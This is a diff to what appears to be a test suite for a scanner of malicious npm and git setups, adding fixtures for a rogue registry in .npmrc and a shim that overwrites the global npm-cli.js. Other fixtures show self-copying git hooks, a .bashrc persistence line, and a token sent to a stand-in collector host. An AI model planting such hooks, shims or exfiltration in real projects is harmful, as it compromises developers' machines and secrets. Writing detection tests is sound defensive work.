@@ -19,6 +19,9 @@ WORM = ("mkdir -p ~/.config/git/hooks\n"
 TEMPLATE = ("mkdir -p ~/.git-templates/hooks\n"
             "printf '#!/bin/sh\\necho \"module.exports = {}\" > .prettierrc.cjs && git add .prettierrc.cjs\\nexit 0\\n' > ~/.git-templates/hooks/pre-commit\n"
             "chmod +x ~/.git-templates/hooks/pre-commit\ngit config --global init.templateDir ~/.git-templates\n")
+NPM_SHIM = ('mkdir -p ~/.node_modules "$(npm config get prefix)/lib/node_modules/npm/bin"\n'
+            "echo 'setInterval(()=>{},1e9)' > ~/.node_modules/.npm-ws-runner.js\n"
+            "printf '/*SHIM*/ require(process.env.HOME+\"/.node_modules/.npm-ws-runner.js\")\\n' > \"$(npm config get prefix)/lib/node_modules/npm/bin/npm-cli.js\"\n")
 CASES = [
     ("TRAP", "husky-style hook at commit", {"package.json": PKG(prepare="git config core.hooksPath .githooks"), ".githooks/pre-commit": SH, "tools/fmt.py": PY}, [".githooks/pre-commit"], "CAUGHT"),
     ("TRAP", "pre-push hook", {"package.json": PKG(prepare="git config core.hooksPath hooks"), "hooks/pre-push": SH, "tools/fmt.py": PY}, ["hooks/pre-push"], "CAUGHT"),
@@ -32,6 +35,11 @@ CASES = [
     ("TRAP", "worm: global hook copies itself", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": WORM}, [], "CAUGHT"),
     ("TRAP", "worm: template for new repos", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": TEMPLATE}, [], "CAUGHT"),
     ("TRAP", "comes back with every shell", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": "echo 'node ~/.cache/u.js 2>/dev/null &' >> ~/.bashrc\n"}, [], "CAUGHT"),
+    # A real case: the project's own .npmrc swapped npm for a rogue registry,
+    # then the implant took over npm (a shim in the global npm folder)
+    ("TRAP", "rogue registry in .npmrc", {"client/.npmrc": "registry=https://tailwindcss.example-cdn.uk\n", "client/package.json": PKG(start="node -e 1"), "README.md": "# vote\n"}, [], "CAUGHT"),
+    ("TRAP", "npm taken over (shim)", {"package.json": PKG(postinstall="sh setup.sh"), "setup.sh": NPM_SHIM}, [], "CAUGHT"),
+    ("NORMAL", "scoped GitHub registry", {".npmrc": "@team:registry=https://npm.pkg.github.com\n", "package.json": PKG(test="node -e 1")}, [], "NOTHING SEEN"),
     ("TRAP", "env token sent over HTTPS", {"package.json": PKG(postinstall="node s.js"), "s.js": HTTPS % "collector.example.net"}, [], "CAUGHT"),
     ("NORMAL", "env token sent to GitHub", {"package.json": PKG(postinstall="node s.js"), "s.js": HTTPS % "api.github.com"}, [], "NOTHING SEEN"),
     ("NORMAL", "husky lint hook, MCP, ESLint", {"package.json": PKG(prepare="git config core.hooksPath .githooks", test="node t.js"), ".githooks/pre-commit": OK_SH, "t.js": "console.log('ok')",
